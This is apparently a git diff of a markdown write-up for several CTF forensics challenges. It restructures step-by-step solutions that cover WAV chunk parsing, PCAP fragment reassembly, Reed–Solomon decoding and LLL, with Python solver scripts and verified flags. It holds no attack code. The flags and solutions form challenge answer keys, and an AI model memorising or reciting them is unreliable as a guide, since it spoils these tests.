-3. Deconvolve all 6 bursts and recover the native token.: Output: Using `TOKEN` as `previous_answer` decrypted Page 1 and passed its SHA-256 check.
-4. Solve Pages 1–18 sequentially to reach Page 19.: Each decrypted page passed `common.decrypt_page`'s SHA-256 integrity check. Summary of recovered parameters and canonical answers: - Page 1 — Spread-spectrum frame with irregular chip timing & Hamming(7,4) - From `pilot.i16` run lengths: `base = 3`, extra...
-5. Decrypt Page 19 (final flag).: Passing Page 18's answer to `decrypt_page(cfg, 19, ans)` produced the SHA-256-verified plaintext flag.
+## Chronological Investigation & Execution
+### Step 1: Inspect the uploaded WAV file and extract `qCFG`.
+Command executed: Output: RIFF chunk enumeration revealed `qCFG` at offset `26252` (payload at bytes `26260..397357`).
 
-## Scripts & Terminal Output Proof
-### `recover_token.py`
+```bash
+ls -la .user_uploaded && file *
+```
+
+*Output (Step Output):*
+```text
+-rw-r--r-- 1 gulshan gulshan 397358 Dec 27 03:02 uploaded_media_1798320723993.wav
+   uploaded_media_1798320723993.wav: RIFF (little-endian) data, WAVE audio, Microsoft PCM, 16 bit, mono 16000 Hz
+```
+
+- Screenshot: Wav Hidden Metadata (`./evidence/joel-s-tuning-fork/01-wav-hidden-metadata.png`)
+
+### Step 2: Parse `qCFG` JSON.
+Confirmed 6 bursts:
+
+*Script (`inspect_audio.py`):*
+```python
+import wave, struct, json, hashlib
+from pathlib import Path
+
+p = Path("Joels_Tuning_Fork.wav")
+raw = p.read_bytes()
+
+print("=== ORIGINAL AUDIO ===")
+print("Filename:", p.name)
+print("File size:", len(raw), "bytes")
+print("SHA256:", hashlib.sha256(raw).hexdigest())
+
+with wave.open(str(p), "rb") as w:
+    print("Channels:", w.getnchannels())
+    print("Sample rate:", w.getframerate(), "Hz")
+    print("Bit depth:", w.getsampwidth()*8)
+    print("Frames:", w.getnframes())
+    print("Duration:", w.getnframes()/w.getframerate(), "seconds")
+
+print("\n=== RIFF CHUNK ANALYSIS ===")
+pos = 12
+
+while pos+8 <= len(raw):
+    tag, size = struct.unpack_from("<4sI", raw, pos)
+    print(f"Offset {pos:6d}: {tag.decode()} | {size} bytes")
+
+    if tag == b"qCFG":
+        payload = raw[pos+8:pos+8+size]
+        cfg = json.loads(payload)
+        Path("replay/qCFG.json").write_bytes(payload)
+
+    pos += 8+size+(size%2)
+
+print("\n=== HIDDEN METADATA ===")
+print("JSON keys:", list(cfg))
+print("Modulated bursts:", len(cfg["bursts"]))
+print("Sealed notebook pages:", len(cfg["notebook"]["pages"]))
+print("Extracted: replay/qCFG.json")
+```
+
+*Output (solver-output.txt):*
+```text
+=== NOTEBOOK REPLAY ===
+Page 01: SHA256 VERIFIED
+Page 14: SHA256 VERIFIED
+Page 15: 93 CRC-valid decodings; 29 blocks; archive SHA256 MATCHED
+Page 16: SHA256 VERIFIED
+Page 18: SHA256 VERIFIED
+Page 19: SHA256 VERIFIED
+
+=== FINAL FLAG ===
+BYPASS_CTF{qu137_57r1n95_571ll_51n9}
+All 19 page digests verified.
+```
+
+- Screenshot: Audio Token Recovery (`./evidence/joel-s-tuning-fork/02-audio-token-recovery.png`)
+
+### Step 3: Deconvolve all 6 bursts and recover the native token.
+Output: Using `TOKEN` as `previous_answer` decrypted Page 1 and passed its SHA-256 check.
+
+*Script (`recover_token.py`):*
 ```python
 import json
 import wave
@@ -4281,48 +4750,27 @@ print("Token length:", len(bytes.fromhex(token)), "bytes")
 print(token)
 ```
 
-### `inspect_audio.py`
-```python
-import wave, struct, json, hashlib
-from pathlib import Path
-
-p = Path("Joels_Tuning_Fork.wav")
-raw = p.read_bytes()
-
-print("=== ORIGINAL AUDIO ===")
-print("Filename:", p.name)
-print("File size:", len(raw), "bytes")
-print("SHA256:", hashlib.sha256(raw).hexdigest())
-
-with wave.open(str(p), "rb") as w:
-    print("Channels:", w.getnchannels())
-    print("Sample rate:", w.getframerate(), "Hz")
-    print("Bit depth:", w.getsampwidth()*8)
-    print("Frames:", w.getnframes())
-    print("Duration:", w.getnframes()/w.getframerate(), "seconds")
-
-print("\n=== RIFF CHUNK ANALYSIS ===")
-pos = 12
-
-while pos+8 <= len(raw):
-    tag, size = struct.unpack_from("<4sI", raw, pos)
-    print(f"Offset {pos:6d}: {tag.decode()} | {size} bytes")
-
-    if tag == b"qCFG":
-        payload = raw[pos+8:pos+8+size]
-        cfg = json.loads(payload)
-        Path("replay/qCFG.json").write_bytes(payload)
-
-    pos += 8+size+(size%2)
-
-print("\n=== HIDDEN METADATA ===")
-print("JSON keys:", list(cfg))
-print("Modulated bursts:", len(cfg["bursts"]))
-print("Sealed notebook pages:", len(cfg["notebook"]["pages"]))
-print("Extracted: replay/qCFG.json")
+*Output (Step Output):*
+```text
+First 16 samples: [ 400.    0. -100.    0.  200.    0.    0.    0.    0.    0.    0.    0.
+       0.    0.    0.    0.]
+   Estimated h: [ 4.  0. -1.  0.  2.]
+   Remaining cal samples (5..32) max abs: 0.0
+   Burst 0 (two-tone ): a= 3 b= 8 worst_rmse=0.31 min_gap=599.64 ks=[11, 4, 6] bytes=320f4b2765286139
+   Burst 1 (phase    ): a= 5 b=10 worst_rmse=0.29 min_gap=330.79 ks=[15, 14, 12] bytes=53d8a6f4e8dd1b69
+   Burst 2 (chirp    ): a= 7 b= 0 worst_rmse=0.30 min_gap=949.15 ks=[7, 12, 6] bytes=a866d29fc01c840e
+   Burst 3 (position ): a= 9 b= 1 worst_rmse=0.00 min_gap=487.90 ks=[10, 5, 11] bytes=24f1b6bacaeefd10
+   Burst 4 (amplitude): a= 7 b=14 worst_rmse=0.32 min_gap=105.56 ks=[5, 10, 4] bytes=cf3a8e4231bdbe26
+   Burst 5 (parallel ): a= 7 b= 6 worst_rmse=0.29 min_gap=423.90 ks=[13, 2, 12] bytes=2bddca1a0f8779b3
+   TOKEN: 320f4b276528613953d8a6f4e8dd1b69a866d29fc01c840e24f1b6bacaeefd10cf3a8e4231bdbe262bddca1a0f8779b3
 ```
 
-### `joel_notebook_replay.py`
+- Screenshot: Notebook Flag Recovery (`./evidence/joel-s-tuning-fork/03-notebook-flag-recovery.png`)
+
+### Step 4: Solve Pages 1–18 sequentially to reach Page 19.
+Each decrypted page passed `common.decrypt_page`'s SHA-256 integrity check. Summary of recovered parameters and canonical answers: - **Page 1 — Spread-spectrum frame with irregular chip timing & Hamming(7,4)** - From `pilot.i16` run lengths: `base = 3`, extra sample period `p = 19`.
+
+*Script (`joel_notebook_replay.py`):*
 ```python
 import json, re, struct, base64, hashlib, zlib, hmac
 from pathlib import Path
@@ -4374,25 +4822,8 @@ if __name__=='__main__':
     print('All 19 page digests verified.')
 ```
 
-### solver-output.txt
-```text
-=== NOTEBOOK REPLAY ===
-Page 01: SHA256 VERIFIED
-Page 14: SHA256 VERIFIED
-Page 15: 93 CRC-valid decodings; 29 blocks; archive SHA256 MATCHED
-Page 16: SHA256 VERIFIED
-Page 18: SHA256 VERIFIED
-Page 19: SHA256 VERIFIED
-
-=== FINAL FLAG ===
-BYPASS_CTF{qu137_57r1n95_571ll_51n9}
-All 19 page digests verified.
-```
-
-## Evidence & Screenshots
-- Wav Hidden Metadata (`./evidence/joel-s-tuning-fork/01-wav-hidden-metadata.png`)
-- Audio Token Recovery (`./evidence/joel-s-tuning-fork/02-audio-token-recovery.png`)
-- Notebook Flag Recovery (`./evidence/joel-s-tuning-fork/03-notebook-flag-recovery.png`)
+### Step 5: Decrypt Page 19 (final flag).
+Passing Page 18's answer to `decrypt_page(cfg, 19, ans)` produced the SHA-256-verified plaintext flag.
 
 ## Verified Flag
 ```text
@@ -4400,7 +4831,7 @@ BYPASS_CTF{qu137_57r1n95_571ll_51n9}
 ```
 
 ## Takeaway
-Deterministic verification across all Forensics layers recovered Joel's Tuning Fork.
+Deterministic verification across all Forensics stages recovered Joel's Tuning Fork.
 
 ---
 
@@ -4413,28 +4844,22 @@ Deterministic verification across all Forensics layers recovered Joel's Tuning F
 - **Techniques:** Lattice / LLL, RSA, GF(2) / Linear Algebra, Reed-Solomon / ECC
 
 ## Challenge Description
-> Last Light Dispatch — 200 The final exchange between two quarantine-zone relay stations was recovered from a damaged field recorder. Neither station answered again.
+> **Last Light Dispatch** — **200** The final exchange between two quarantine-zone relay stations was recovered from a damaged field recorder. Neither station answered again.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/last%20light%20dispatch)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 The capture contains a damaged, IPv4-fragmented UDP transmission encoding a 55-stage hash-chained archive sequence. The first stage is controlled by a plaintext JSON descriptor (`LDC3`) and a CRC-protected anchor dispatch (`LDP3`). Archives 1 through 54 each contain two `LNP3`-wrapped JSON puzzle records drawn from 94 distinct problem types (combinatorial optimization, signal processing, DSP/audio decoding, finite-field algebra, binary/image forensics, graph theory, grammar induction, and reversible VM reversal).
 
-1. `Last_Light_Dispatch.pcap` is a standard little-endian PCAP v2.4 file (`magic=0xa1b2c3d4`, `link=1` Ethernet, `snaplen=65535`) containing 4,104 Ethernet frames. 2. Every frame carries IPv4 (`0x0800`) and UDP (`proto=17`) traffic strictly in one direction: `192.0.2.11` → `198.51.100.31`. 3. Only 2 IPv4 packets are unfragmented; the remaining 4,102 packets form 2,051 two-fragment IPv4 datagrams (grouped by IPv4 Identification field). 4.
+1. `Last_Light_Dispatch.pcap` is a standard little-endian PCAP v2.4 file (`magic=0xa1b2c3d4`, `link=1` Ethernet, `snaplen=65535`) containing **4,104** Ethernet frames. 2. Every frame carries IPv4 (`0x0800`) and UDP (`proto=17`) traffic strictly in one direction: `192.0.2.11` → `198.51.100.31`. 3. Only **2** IPv4 packets are unfragmented; the remaining **4,102** packets form **2,051** two-fragment IPv4 datagrams (grouped by IPv4 Identification field). 4.
 
-## Core Mechanism / Vulnerability / Math
-The `LDC3` control record specifies the entire wire format and decryption chain: Key protocol properties that made recovery deterministic: - IPv4 Fragment Reassembly: Each fragmented UDP datagram is split across two IPv4 fragments sharing an IP ID, often arriving out of order. Sorting fragments by `(frag_offset 8)` and copying them into a buffer reconstructs the complete UDP header and payload. - Integrity Filtering: For `LDA3` records, CRC-32 over `[magic .. payload]` uniquely isolates the 1,901 genuine chunks (0 parts have multiple CRC-valid variants) and discards all 108 corrupted duplicates.
+**Core Mechanism:** The `LDC3` control record specifies the entire wire format and decryption chain: Key protocol properties that made recovery deterministic: - **IPv4 Fragment Reassembly:** Each fragmented UDP datagram is split across two IPv4 fragments sharing an IP ID, often arriving out of order. Sorting fragments by `(frag_offset * 8)` and copying them into a buffer reconstructs the complete UDP header and payload. - **Integrity Filtering:** For `LDA3` records, CRC-32 over `[magic ..
 
-## Step-by-Step Execution
-1. Challenge Overview: The capture contains a damaged, IPv4-fragmented UDP transmission encoding a 55-stage hash-chained archive sequence.
-2. Initial Observations: 1. `Last_Light_Dispatch.pcap` is a standard little-endian PCAP v2.4 file (`magic=0xa1b2c3d4`, `link=1` Ethernet, `snaplen=65535`) containing 4,104 Ethernet frames. 2.
-3. Technical Analysis: The `LDC3` control record specifies the entire wire format and decryption chain: Key protocol properties that made recovery deterministic: - IPv4 Fragment Reassembly: Each fragmented UDP datagram is split across two...
-4. Solution Walkthrough: Step 1: Identify file format and inspect packet distribution `file` confirmed a standard PCAP file. Because `tcpdump` returned `Permission denied` on the uploaded file path, a direct Python PCAP parser was used to...
-5. Solution Script / Proof of Concept: Core extraction and reassembly (`extract.py`, 111 lines): Decryption and `LNP3` parser (`solver.py`, 6,356 lines total containing all 94 solvers): Full solver script location: `solver.py` Key solver techniques used...
-6. Result: Running `solver.py` verified all 54 chained archives and decrypted archive 55 directly to the flag: Flag: `BYPASS_CTF{last_light_dispatch_bc8fe783552f2afacf5b184c5fdb749d}`
+## Chronological Investigation & Execution
+### Step 1: Challenge Overview
+The capture contains a damaged, IPv4-fragmented UDP transmission encoding a 55-stage hash-chained archive sequence. The first stage is controlled by a plaintext JSON descriptor (`LDC3`) and a CRC-protected anchor dispatch (`LDP3`).
 
-## Scripts & Terminal Output Proof
-### `inspect_pcap.py`
+*Script (`inspect_pcap.py`):*
 ```python
 import struct
 import socket
@@ -4502,7 +4927,12 @@ assert pos == len(raw)
 print("Capture parsing: PASSED")
 ```
 
-### `extract.py`
+- Screenshot: Pcap Fragmentation Analysis (`./evidence/last-light-dispatch/01-pcap-fragmentation-analysis.png`)
+
+### Step 2: Initial Observations
+1. `Last_Light_Dispatch.pcap` is a standard little-endian PCAP v2.4 file (`magic=0xa1b2c3d4`, `link=1` Ethernet, `snaplen=65535`) containing **4,104** Ethernet frames. 2.
+
+*Script (`extract.py`):*
 ```python
 import struct, zlib, hashlib, json
 from collections import defaultdict
@@ -4617,7 +5047,7 @@ for r in recs1:
     print(json.dumps(r, indent=2))
 ```
 
-### extraction-output.txt
+*Output (extraction-output.txt):*
 ```text
 Verified LDP3 anchor: DISPATCH-D8CB3FBE116CBED3C87543FE3C9C0D44580C54298F89AC54
 LDA3 archives: 55 (1..55), multi-valid-crc parts: 0
@@ -4657,7 +5087,12 @@ Archive 1: 2 records
 ... (output truncated; see full log in repo)
 ```
 
-### solver-output.txt
+- Screenshot: Udp Reassembly Dispatch (`./evidence/last-light-dispatch/02-udp-reassembly-dispatch.png`)
+
+### Step 3: Technical Analysis
+The `LDC3` control record specifies the entire wire format and decryption chain: Key protocol properties that made recovery deterministic: - **IPv4 Fragment Reassembly:** Each fragmented UDP datagram is split across two IPv4 fragments sharing an IP ID, often...
+
+*Output (solver-output.txt):*
 ```text
 seq= 1 CACHED: ['Latent Channel', 'Masked Parity Volume']
 seq= 2 CACHED: ['Fragmented Seating', 'Interference Spectrum']
@@ -4697,10 +5132,16 @@ seq=35 CACHED: ['Residue Mirror', 'Sable Grammar: Fractured Dialects']
 ... (output truncated; see full log in repo)
 ```
 
-## Evidence & Screenshots
-- Pcap Fragmentation Analysis (`./evidence/last-light-dispatch/01-pcap-fragmentation-analysis.png`)
-- Udp Reassembly Dispatch (`./evidence/last-light-dispatch/02-udp-reassembly-dispatch.png`)
-- Archive Flag Recovery (`./evidence/last-light-dispatch/03-archive-flag-recovery.png`)
+- Screenshot: Archive Flag Recovery (`./evidence/last-light-dispatch/03-archive-flag-recovery.png`)
+
+### Step 4: Solution Walkthrough
+Step 1: Identify file format and inspect packet distribution `file` confirmed a standard PCAP file. Because `tcpdump` returned `Permission denied` on the uploaded file path, a direct Python PCAP parser was used to inspect headers and flows.
+
+### Step 5: Solution Script / Proof of Concept
+Core extraction and reassembly (`extract.py`, 111 lines): Decryption and `LNP3` parser (`solver.py`, 6,356 lines total containing all 94 solvers): *Full solver script location:* `solver.py` *Key solver techniques used across the 94 record types:* - **MILP...
+
+### Step 6: Result
+Running `solver.py` verified all 54 chained archives and decrypted archive 55 directly to the flag: **Flag:** `BYPASS_CTF{last_light_dispatch_bc8fe783552f2afacf5b184c5fdb749d}`
 
 ## Verified Flag
 ```text
@@ -4708,7 +5149,7 @@ BYPASS_CTF{last_light_dispatch_bc8fe783552f2afacf5b184c5fdb749d}
 ```
 
 ## Takeaway
-Deterministic verification across all Forensics layers recovered Last Light Dispatch.
+Deterministic verification across all Forensics stages recovered Last Light Dispatch.
 
 ---
 
@@ -4721,28 +5162,31 @@ Deterministic verification across all Forensics layers recovered Last Light Disp
 - **Techniques:** Lattice / LLL, RSA, VCD / Logic Trace, DSP / Audio
 
 ## Challenge Description
-> 150 In the ruined corridors of Saint Mary's Hospital, a Firefly recorder preserves a sequence of damaged diagnostic sweeps. Its technicians recorded an experiment in the relationships between their original signals before sealing a final message. The surviving recording is all that remains. Recover what the waves remember.
+> **150** In the ruined corridors of Saint Mary's Hospital, a Firefly recorder preserves a sequence of damaged diagnostic sweeps. Its technicians recorded an experiment in the relationships between their original signals before sealing a final message. The surviving recording is all that remains. Recover what the waves remember.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/mercys%20last%20resonance)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 `Mercys_Last_Resonance.wav` is a two-channel (I/Q) 24 kHz PCM16 audio recording containing a multi-stage digital signal processing, algebraic error-correction, graph routing, modular constraint optimization, and lattice cryptanalysis pipeline. The first 137.2 seconds (`3,292,800` frames) encode a zlib-compressed JSON specification across 980 Reed–Solomon–protected chirp pages.
 
-1. Extracting `Mercys_Last_Resonance.wav.tar.gz` produced `Mercys_Last_Resonance.wav` (`21,206,522` bytes). 2. Inspecting the WAV header revealed: - Channels: 2 (stereo) - Sample width: 2 bytes (signed PCM16, little-endian) - Sample rate: `24000` Hz - Total frames: `5,301,360` (`220.89` seconds) - Custom RIFF chunk: `MRCY` (size `1,029` bytes at offset `44`), containing a JSON object (`"station": "MERCY / SLC / diagnostic sweep archive"`) with a `"register"` specification and `"capture_offset_frames": 3292800`. 3.
+1. Extracting `Mercys_Last_Resonance.wav.tar.gz` produced `Mercys_Last_Resonance.wav` (`21,206,522` bytes). 2. Inspecting the WAV header revealed: - **Channels:** 2 (stereo) - **Sample width:** 2 bytes (signed PCM16, little-endian) - **Sample rate:** `24000` Hz - **Total frames:** `5,301,360` (`220.89` seconds) - **Custom RIFF chunk:** `MRCY` (size `1,029` bytes at offset `44`), containing a JSON object (`"station": "MERCY / SLC / diagnostic sweep archive"`) with a `"register"` specification and `"capture_offset_frames": 3292800`. 3.
 
-## Core Mechanism / Vulnerability / Math
-The challenge consists of five sequential layers, each verified cryptographically or algebraically before proceeding to the next: 1. Chirp-Modulated Register & Reed–Solomon ($\mathbb{F}_{257}$): Each of the 980 pages contains 35 symbols of 96 frames (`3,360` frames/page). Symbols `0..256` are encoded as linear frequency chirps $z[n] = A \exp(i\phi[n])$ with $\phi[n+1]-\phi[n] = \frac{2\pi}{24000}(700 + 320a + 250b\cdot n/96)$ where $\text{symbol} = 17a + b$.
+**Core Mechanism:** The challenge consists of five sequential layers, each verified cryptographically or algebraically before proceeding to the next: 1. **Chirp-Modulated Register & Reed–Solomon (F_257):** Each of the 980 pages contains 35 symbols of 96 frames (`3,360` frames/page). Symbols `0..256` are encoded as linear frequency chirps z[n] = A exp(iphi[n]) with phi[n+1]-phi[n] = frac2pi24000(700 + 320a + 250b· n/96) where textsymbol = 17a + b.
 
-## Step-by-Step Execution
-1. Extract the archive and inspect the WAV structure and `MRCY` RIFF chunk.: Inspecting the RIFF chunks with Python revealed the `MRCY` chunk containing the register parameters (`sample_rate: 24000`, `symbol_frames: 96`, `symbols_per_page: 35`, `page_count: 980`, `field: 257`, `compressed_bytes: 23514`, `capture_offset_frames:...
-2. Demodulate the 980 pages and decode the zlib-compressed archive metadata.: Running `python3 mercy/decode_pages.py` correlated all 980 pages against the 257 chirp templates, repaired up to 4 errors per page via Berlekamp–Welch over $\mathbb{F}_{257}$, and decompressed `mercy/decoded_payload.bin`:
-3. Synchronize, calibrate, and deconvolve all 240 MIMO passes.: Running `python3 mercy/solve_mimo.py` recovered the wiring, lag, `(bank, receiver)` address, and 3-tap channel matrices for all 240 passes, then solved for the 8 integer-IQ source signals per bank (`mercy/sources.npy`):
-4. Recover polynomial numerators, verify intersection pairs, and decrypt `sealed_audit`.: `python3 mercy/recover_polys.py` verified that every bank's lattice-quantized polynomials matched `max_dev <= 0.010` and produced exactly 4 valid intersection pairs.
-5. Solve the cross-bank phase audit DP and decrypt `sealed_polarity_ledger`.: Running `python3 mercy/solve_audit.py` found the optimal equation index per bank with weighted disagreement `48` and decrypted `sealed_polarity_ledger`:
-6. Solve the 56-item subset-sum via LLL and decrypt `final_envelope`.: After exporting the 56 edge records and weights to `mercy/subset.json`, running `python3 mercy/solve_final.py` (`mpmath` LLL with `delta=0.75, dps=70, N_scale=1024`) recovered the polarity bits and decrypted the flag:
+## Chronological Investigation & Execution
+### Step 1: Extract the archive and inspect the WAV structure and `MRCY` RIFF chunk.
+Inspecting the RIFF chunks with Python revealed the `MRCY` chunk containing the register parameters (`sample_rate: 24000`, `symbol_frames: 96`, `symbols_per_page: 35`, `page_count: 980`, `field: 257`, `compressed_bytes: 23514`, `capture_offset_frames: 3292800`).
 
-## Scripts & Terminal Output Proof
-### `inspect_audio.py`
+```bash
+mkdir -p mercy && tar -tzvf media_1798298015932_a388ea42.gz && tar -xzvf media_1798298015932_a388ea42.gz -C mercy && ls -la mercy
+```
+
+- Screenshot: Wav Register Inspection (`./evidence/mercy-s-last-resonance/01-wav-register-inspection.png`)
+
+### Step 2: Demodulate the 980 pages and decode the zlib-compressed archive metadata.
+Running `python3 mercy/decode_pages.py` correlated all 980 pages against the 257 chirp templates, repaired up to 4 errors per page via Berlekamp–Welch over F_257, and decompressed `mercy/decoded_payload.bin`:
+
+*Script (`inspect_audio.py`):*
 ```python
 import wave
 import struct
@@ -4795,29 +5239,62 @@ print("Capture offset:", cfg.get("capture_offset_frames"))
 print("Metadata extraction: PASSED")
 ```
 
-### chirp-output.txt
+*Output (Step Output):*
 ```text
 Decoded 980 pages! total_errs=2472, max_errs=4
-Decompressed 39314 bytes!
-First 500 bytes: b'{"station":"Firefly medical acoustics / SLC","record":"MERCY / interchange archive 24","archive_note":"Receiver passes out of sequence. Channel wiring changes between passes. The redundant calibration and the original equations must reconcile before the archive opens.","acquisition":{"sample_rate":24000,"sample_type":"stereo signed PCM16, little endian; left and right form the real and imaginary axes after correcting the receiver wiring","banks":24,"passes_per_bank":10,"sources_per_bank":8,"fixe'
+   Decompressed 39314 bytes!
 ```
 
-### mimo-output.txt
+- Screenshot: Chirp Reed Solomon Decoding (`./evidence/mercy-s-last-resonance/02-chirp-reed-solomon-decoding.png`)
+
+### Step 3: Synchronize, calibrate, and deconvolve all 240 MIMO passes.
+Running `python3 mercy/solve_mimo.py` recovered the wiring, lag, `(bank, receiver)` address, and 3-tap channel matrices for all 240 passes, then solved for the 8 integer-IQ source signals per bank (`mercy/sources.npy`):
+
+*Output (Step Output):*
 ```text
 All 240 passes (24 banks x 10 receivers) synced and calibrated!
-  Bank 5 done, max_resid so far = 0.000000e+00
-  Bank 11 done, max_resid so far = 0.000000e+00
-  Bank 17 done, max_resid so far = 0.000000e+00
-  Bank 23 done, max_resid so far = 0.000000e+00
-All 24 banks deconvolved! Overall max_resid = 0.000000e+00
+     Bank 5 done, max_resid so far = 0.000000e+00
+     Bank 11 done, max_resid so far = 0.000000e+00
+     Bank 17 done, max_resid so far = 0.000000e+00
+     Bank 23 done, max_resid so far = 0.000000e+00
+   All 24 banks deconvolved! Overall max_resid = 0.000000e+00
 ```
 
-## Evidence & Screenshots
-- Wav Register Inspection (`./evidence/mercy-s-last-resonance/01-wav-register-inspection.png`)
-- Chirp Reed Solomon Decoding (`./evidence/mercy-s-last-resonance/02-chirp-reed-solomon-decoding.png`)
-- Mimo Signal Deconvolution (`./evidence/mercy-s-last-resonance/03-mimo-signal-deconvolution.png`)
-- Polynomial Route Phase Audit (`./evidence/mercy-s-last-resonance/04-polynomial-route-phase-audit.png`)
-- Lll Flag Recovery (`./evidence/mercy-s-last-resonance/05-lll-flag-recovery.png`)
+- Screenshot: Mimo Signal Deconvolution (`./evidence/mercy-s-last-resonance/03-mimo-signal-deconvolution.png`)
+
+### Step 4: Recover polynomial numerators, verify intersection pairs, and decrypt `sealed_audit`.
+`python3 mercy/recover_polys.py` verified that every bank's lattice-quantized polynomials matched `max_dev <= 0.010` and produced exactly 4 valid intersection pairs. Running `python3 mercy/solve_route.py` found the unique route from `start = 2` to `finish = 1` and decrypted `sealed_audit` (`mercy/audit.json`):
+
+*Output (Step Output):*
+```text
+Found 1 valid route(s)!
+   Solution 0: sha256=f169778fc446cb6a0afe4dca416fe79f2cbda036ba044d6dc52847eaec2d8007 (match=True)
+```
+
+- Screenshot: Polynomial Route Phase Audit (`./evidence/mercy-s-last-resonance/04-polynomial-route-phase-audit.png`)
+
+### Step 5: Solve the cross-bank phase audit DP and decrypt `sealed_polarity_ledger`.
+Running `python3 mercy/solve_audit.py` found the optimal equation index per bank with weighted disagreement `48` and decrypted `sealed_polarity_ledger`:
+
+*Output (Step Output):*
+```text
+max bank span in audit rows: 2
+   Best weighted disagreement: 48 (expected 48)
+   Best sequence: (6, 7, 1, 5, 4, 5, 2, 4, 7, 6, 3, 6, 7, 0, 7, 3, 4, 0, 1, 0, 1, 1, 0, 7)
+   Ledger sha256=4991766f21839767dc3f7f592b8e8843f1768a59778440513f51e7fd5d0aee59 (match=True)
+```
+
+- Screenshot: Lll Flag Recovery (`./evidence/mercy-s-last-resonance/05-lll-flag-recovery.png`)
+
+### Step 6: Solve the 56-item subset-sum via LLL and decrypt `final_envelope`.
+After exporting the 56 edge records and weights to `mercy/subset.json`, running `python3 mercy/solve_final.py` (`mpmath` LLL with `delta=0.75, dps=70, N_scale=1024`) recovered the polarity bits and decrypted the flag:
+
+*Output (Step Output):*
+```text
+Bits: 11010110001111100011010011001010111010000010001010001011
+   Final sha256=6f59be620a25ce6648410557097a06d1c402785a7826034feb74a1e996e432e5 (match=True)
+   FLAG: BYPASS_CTF{7h3_r3pl4y_4w4k35_wh47_7h3_w0rld_f0r907}
+```
 
 ## Verified Flag
 ```text
@@ -4825,7 +5302,7 @@ BYPASS_CTF{7h3_r3pl4y_4w4k35_wh47_7h3_w0rld_f0r907}
 ```
 
 ## Takeaway
-Deterministic verification across all Forensics layers recovered Mercy's Last Resonance.
+Deterministic verification across all Forensics stages recovered Mercy's Last Resonance.
 
 ---
 
@@ -4842,128 +5319,14 @@ Deterministic verification across all Forensics layers recovered Mercy's Last Re
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/palimpest%20index)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Recover the hidden dispatch and verify the final flag for Palimpsest Index.
 
-## Core Mechanism / Vulnerability / Math
-=== CLOCK CALIBRATION === Medium 0: offset=7876, consensus=12/15 Medium 1: offset=3379, consensus=12/15 === SHA256 CHAIN VALIDATION === Matched HIX2 records: 120 Verified chain length: 24 Data chunks: 3 Compressed stream: 62 bytes === RECOVERED DISPATCH === DISPATCH-DA1A39E06F54B507FA8DF85514F6775DDE6CC6230B467659 === PLX4 ARCHIVE REASSEMBLY === Recovered archives: 61 Unique parts: 2732 Encrypted bytes: 1295972 Mode: cached-answer replay === SEQUENTIAL DECRYPTION === Stages 1-01: DECRYPTED |...
+**Core Mechanism:** === CLOCK CALIBRATION === Medium 0: offset=7876, consensus=12/15 Medium 1: offset=3379, consensus=12/15 === SHA256 CHAIN VALIDATION === Matched HIX2 records: 120 Verified chain length: 24 Data chunks: 3 Compressed stream: 62 bytes === RECOVERED DISPATCH === DISPATCH-DA1A39E06F54B507FA8DF85514F6775DDE6CC6230B467659 === PLX4 ARCHIVE REASSEMBLY === Recovered archives: 61 Unique parts: 2732 Encrypted bytes: 1295972 Mode: cached-answer replay === SEQUENTIAL DECRYPTION === Stages 1-01: DECRYPTED |...
 
-## Step-by-Step Execution
-1. Parse structured challenge artifacts and integrity manifests.
-2. Solve each stage constraint / cryptographic layer deterministically.
-3. Verify SHA-256 checksums and extract final flag.
-
-## Scripts & Terminal Output Proof
-### `run_all.py`
-```python
-import sys, json
-sys.path.insert(0, '.')
-import palimpsest as P
-import solvers
-
-def main():
-    start = int(sys.argv[1]) if len(sys.argv) > 1 else 1
-    prev = P.INITIAL
-    state_path = './state.json'
-    try:
-        with open(state_path) as f:
-            state = json.load(f)
-    except FileNotFoundError:
-        state = {}
-
-    if start > 1 and str(start - 1) in state:
-        prev = state[str(start - 1)]
-
-    for seq in range(1, 62):
-        if seq < start and str(seq) in state:
-            prev = state[str(seq)]
-            continue
-        raw = P.decrypt_stage(seq, prev)
-        if seq == 61:
-            print(f'\n*** STAGE 61 (TERMINAL) ***')
-            try:
-                print(raw.decode('utf-8'))
-            except Exception:
-                print(raw[:500])
-            return
-        recs = P.parse_plr4(raw)
-        answers = []
-        unknown = []
-        for idx, (hdr, files) in enumerate(recs):
-            rname = hdr.get('record')
-            if rname not in solvers.SOLVERS:
-                unknown.append((idx, hdr, files))
-            else:
-                ans = solvers.SOLVERS[rname](hdr, files)
-                answers.append(ans)
-        if unknown:
-            print(f'\n[STAGE {seq}] {len(recs)} records ({len(unknown)} unknown):')
-            for idx, hdr, files in unknown:
-                print(f'  --- Record {idx}: {hdr.get("record")} ---')
-                print('  SPEC:', hdr.get('specification', ''))
-                for fn, body in files:
-                    print(f'  FILE {fn} ({len(body)} bytes):')
-                    try:
-                        txt = body.decode('utf-8')
-                        print('   ', txt[:600].replace('\n', '\n    '))
-                    except Exception:
-                        print('   ', body[:96].hex())
-            return
-        prev = '\n'.join(answers)
-        state[str(seq)] = prev
-        with open(state_path, 'w') as f:
-            json.dump(state, f)
-        rnames = [h.get('record') for h, _ in recs]
-        print(f'[STAGE {seq:2d}] OK: {rnames} (ans_len={len(prev)})')
-
-if __name__ == '__main__':
-    main()
-```
-
-### dispatch-output.txt
-```text
-=== CLOCK CALIBRATION ===
-Medium 0: offset=7876, consensus=12/15
-Medium 1: offset=3379, consensus=12/15
-
-=== SHA256 CHAIN VALIDATION ===
-Matched HIX2 records: 120
-Verified chain length: 24
-Data chunks: 3
-Compressed stream: 62 bytes
-
-=== RECOVERED DISPATCH ===
-DISPATCH-DA1A39E06F54B507FA8DF85514F6775DDE6CC6230B467659
-```
-
-### solver-output.txt
-```text
-=== PLX4 ARCHIVE REASSEMBLY ===
-Recovered archives: 61
-Unique parts: 2732
-Encrypted bytes: 1295972
-Mode: cached-answer replay
-
-=== SEQUENTIAL DECRYPTION ===
-Stages 1-01: DECRYPTED | Records: 2
-Stages 1-10: DECRYPTED | Records: 20
-Stages 1-20: DECRYPTED | Records: 40
-Stages 1-30: DECRYPTED | Records: 60
